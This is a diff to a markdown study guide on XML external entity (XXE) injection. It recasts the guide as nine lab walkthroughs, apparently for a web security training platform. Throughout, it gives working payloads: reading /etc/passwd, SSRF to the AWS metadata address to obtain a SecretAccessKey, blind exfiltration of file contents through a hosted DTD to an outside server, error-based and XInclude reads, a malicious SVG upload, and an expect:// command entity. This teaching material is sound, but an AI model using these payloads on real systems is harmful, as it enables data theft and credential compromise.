@@ -4,6 +4,37 @@
 
 > **In plain words:** A crafted XML message makes the server read files or contact other systems.
 
+XML has an old party trick: "before you read this letter, go and fetch that file and paste it here." Many servers still do it, for anyone who asks. You can guess what we're going to ask for.
+
+**On this page:** [What it is](#what-it-is) · [Impact](#impact) · [XML basics](#xml-basics) · [Labs](#labs) · [More places to look](#more-places-to-look) · [Mitigation](#mitigation)
+
+<details>
+<summary><b>Jump to a lab (9)</b></summary>
+
+1. [Read files](#lab-read-files)
+2. [Reach internal systems (SSRF)](#lab-reach-internal-systems-ssrf)
+3. [Blind XXE with an external server](#lab-blind-xxe-with-an-external-server)
+4. [Blind XXE with parameter entities](#lab-blind-xxe-with-parameter-entities)
+5. [Send data to your server](#lab-send-data-to-your-server)
+6. [Read data through an error message](#lab-read-data-through-an-error-message)
+7. [Reuse a DTD already on the server](#lab-reuse-a-dtd-already-on-the-server)
+8. [XInclude](#lab-xinclude)
+9. [XXE through an image upload](#lab-xxe-through-an-image-upload)
+
+</details>
+
+## What it is
+
+**XML injection** changes the XML an app processes, to alter its behaviour or read data. The best-known form is **XML external entity (XXE) injection**: the attacker's XML tells the parser to load a file or an address.
+
+## Impact
+
+- Files on the server are read, including passwords and keys.
+- The server contacts internal systems for the attacker (SSRF).
+- Cloud credentials are stolen.
+- Very large or nested XML can crash the service.
+- In rare setups, commands can run.
+
 ## XML basics
 
 - **XML** stores and transfers data in tags, in a tree structure. JSON has replaced it in many places.
@@ -14,42 +45,50 @@
 
 **XML injection** changes the XML an app processes, to alter its behaviour or read data.
 
-## XXE injection
+## Labs
 
-XML external entity (XXE) injection abuses external entities. It can read files on the server or make the server contact other systems.
-
-### 1. Read files
-
-A stock check sends this XML:
+Most of these labs use the **Check stock** request, which sends this XML:
 
 ```xml
 <?xml version="1.0" encoding="UTF-8"?>
-<stockCheck><productId>381</productId></stockCheck>
+<stockCheck><productId>381</productId><storeId>1</storeId></stockCheck>
 ```
 
-1. Add a `DOCTYPE` with an external entity that points to a file.
-2. Use that entity in a value that appears in the reply:
+### Lab: Read files
+
+**Goal:** Read `/etc/passwd`.
+
+**Method:** Define an entity that points to the file, then use it where the reply repeats your input.
+
+**Steps**
+
+1. Click **Check stock** and send the request to Repeater.
+2. Add a `DOCTYPE` line and replace the product number with `&xxe;`:
 
 ```xml
 <?xml version="1.0" encoding="UTF-8"?>
 <!DOCTYPE foo [ <!ENTITY xxe SYSTEM "file:///etc/passwd"> ]>
-<stockCheck><productId>&xxe;</productId></stockCheck>
+<stockCheck><productId>&xxe;</productId><storeId>1</storeId></stockCheck>
 ```
 
-3. The reply contains the file.
+3. The error "Invalid product ID" is followed by the file.
 
-### 2. Reach internal systems (SSRF)
+### Lab: Reach internal systems (SSRF)
 
-This lab uses the AWS EC2 metadata address.
+**Goal:** Steal the server's cloud key.
 
-1. Add the entity between the XML declaration and `stockCheck`:
+**Method:** Point the entity at the AWS metadata address, which only the server can reach.
+
+**Steps**
+
+1. Add this line and use `&xxe;` as the product ID:
 
 ```xml
 <!DOCTYPE test [ <!ENTITY xxe SYSTEM "http://169.254.169.254/"> ]>
 ```
 
-2. Replace the product number with `&xxe;`. The error message shows a folder name.
-3. Add each folder to the URL until you reach:
+2. The reply shows a folder name. Add it to the URL and send again.
+3. Repeat until you reach:
 
 ```text
 http://169.254.169.254/latest/meta-data/iam/security-credentials/admin
@@ -57,29 +96,47 @@ http://169.254.169.254/latest/meta-data/iam/security-credentials/admin
 
 4. The reply contains the `SecretAccessKey`.
 
-### 3. Blind XXE
+### Lab: Blind XXE with an external server
 
-The app is vulnerable but does not show the entity's value.
+**Goal:** Prove XXE when nothing is shown.
 
-#### Detect it with an external server
+**Method:** If the server looks up your domain, it processed your entity.
 
-1. Point the entity at Burp Collaborator and use `&xxe;` as the product ID:
+**Steps**
+
+1. Add this line and use `&xxe;` as the product ID:
 
 ```xml
 <!DOCTYPE stockCheck [ <!ENTITY xxe SYSTEM "http://YOUR-COLLABORATOR"> ]>
 ```
 
-2. If normal entities are blocked, use a parameter entity. It is called inside the DTD, so the product ID stays unchanged:
+2. Poll **Collaborator**. DNS and HTTP requests confirm it.
+
+### Lab: Blind XXE with parameter entities
+
+**Goal:** Do the same when normal entities are blocked.
+
+**Method:** A parameter entity (`%`) is used inside the `DOCTYPE`, so you don't touch the product ID.
+
+**Steps**
+
+1. Add this line and leave the rest unchanged:
 
 ```xml
 <!DOCTYPE stockCheck [<!ENTITY % xxe SYSTEM "http://YOUR-COLLABORATOR"> %xxe; ]>
 ```
 
-3. DNS or HTTP requests in Collaborator confirm the flaw.
+2. Poll **Collaborator**.
 
-#### Send data to an external server
+### Lab: Send data to your server
 
-1. Host this DTD on the exploit server:
+**Goal:** Receive the contents of `/etc/hostname`.
+
+**Method:** Your own DTD reads the file and puts it in a URL that the server then visits.
+
+**Steps**
+
+1. On the exploit server, host this DTD:
 
 ```xml
 <!ENTITY % file SYSTEM "file:///etc/hostname">
@@ -88,21 +145,25 @@ The app is vulnerable but does not show the entity's value.
 %exfil;
 ```
 
-2. Copy its URL and send this in the stock check:
+2. Copy its URL and add this to the stock check:
 
 ```xml
 <!DOCTYPE foo [<!ENTITY % xxe SYSTEM "YOUR-DTD-URL"> %xxe;]>
 ```
 
-How it works:
+3. Poll **Collaborator**. The HTTP request contains the file after `?x=`.
 
-- `file` holds the file contents.
-- `eval` creates a new entity called `exfil`.
-- `exfil` requests a URL that contains the file contents.
+**What each part does:** `file` holds the contents, `eval` creates `exfil`, and `exfil` visits the URL.
 
-#### Read data through an error message
+### Lab: Read data through an error message
 
-Host this DTD and load it in the same way:
+**Goal:** Read `/etc/passwd` from an error.
+
+**Method:** Ask for a file that doesn't exist and use the secret as its name. The error repeats the name.
+
+**Steps**
+
+1. Host this DTD:
 
 ```xml
 <!ENTITY % file SYSTEM "file:///etc/passwd">
@@ -111,11 +172,18 @@ Host this DTD and load it in the same way:
 %error;
 ```
 
-The server tries to open a file that does not exist. The error message includes the "file name", which is really the contents of `/etc/passwd`.
+2. Load it from the stock check, as in the previous lab.
+3. Read the file in the error message.
 
-#### Reuse a DTD already on the server
+### Lab: Reuse a DTD already on the server
 
-This helps when outgoing connections are blocked. An internal DTD may redefine an entity from an external DTD, and that external DTD can be a local file.
+**Goal:** Read `/etc/passwd` when outgoing connections are blocked.
+
+**Method:** Load a DTD that is already on the server and redefine one of its entities with the error trick.
+
+**Steps**
+
+1. Add this to the stock check:
 
 ```xml
 <!DOCTYPE message [
@@ -130,29 +198,38 @@ This helps when outgoing connections are blocked. An internal DTD may redefine a
 ]>
 ```
 
-- `local_dtd` loads a DTD that exists on the server.
-- `ISOamso` is already defined there. It is redefined to contain the error trick above.
-- Loading `local_dtd` runs the new definition.
+2. Send it and read the file in the error.
 
-### 4. Hidden places to test
+**What each part does:** `local_dtd` loads the existing file, and `ISOamso` is an entity from it that you replace.
 
-XML is sometimes added on the server, so you do not see it in the request. Try a URL-encoded entity such as `%26entity;` in a value. An "entities are not allowed" message shows that an XML parser is in use.
+### Lab: XInclude
 
-#### XInclude
+**Goal:** Read `/etc/passwd` when you control only one value.
 
-The app may place your value inside its own XML, for example in a SOAP request. You cannot add a `DOCTYPE`, but XInclude works inside a single value. Replace the product ID with:
+**Method:** The server puts your value inside its own XML, for example a SOAP message. You can't add a `DOCTYPE`, but XInclude works anywhere.
+
+**Steps**
+
+1. Send the **Check stock** request to Repeater. The body is not XML.
+2. Replace the product ID with this, URL-encoded:
 
 ```xml
 <foo xmlns:xi="http://www.w3.org/2001/XInclude"><xi:include parse="text" href="file:///etc/passwd"/></foo>
 ```
 
-**SOAP** is an XML-based message format with an envelope, a header and a body. It can run over HTTP or SMTP.
+3. The error contains the file.
 
-#### File upload
+**SOAP** is an XML message with an envelope, a header and a body. It can run over HTTP or SMTP.
 
-DOCX and SVG files contain XML. An image feature may accept SVG even if it only expects PNG or JPEG.
+### Lab: XXE through an image upload
 
-1. Save this as an `.svg` file:
+**Goal:** Read the server's host name.
+
+**Method:** An SVG image is XML. The server reads it to create your avatar.
+
+**Steps**
+
+1. Save this as `image.svg`:
 
 ```xml
 <?xml version="1.0" standalone="yes"?>
@@ -162,12 +239,13 @@ DOCX and SVG files contain XML. An image feature may accept SVG even if it only 
 </svg>
 ```
 
-2. Upload it as the avatar on a comment.
-3. Open the image. It displays the server's host name.
+2. Post a comment with it as your avatar.
+3. Open the avatar. The host name is drawn in the image. Submit it.
 
-### 5. Change the content type
+## More places to look
 
-Some apps that expect form data also accept XML. Try sending the same data both ways:
+- **Hidden XML:** try `%26entity;` in a normal value. "Entities are not allowed" shows that an XML parser is in use.
+- **Changed content type:** some apps that expect form data also accept XML. Send both and compare:
 
 ```http
 POST /action HTTP/1.0
@@ -185,11 +263,7 @@ Content-Length: 52
 <?xml version="1.0" encoding="UTF-8"?><foo>bar</foo>
 ```
 
-If the second one works, test it for XXE.
-
-### Can XXE run commands?
-
-Rarely. In PHP it is possible if the `expect` extension is installed and its `expect://` wrapper is available:
+- **Running commands:** rarely possible. PHP needs the `expect` extension:
 
 ```xml
 <!ENTITY xxe SYSTEM "expect://id">
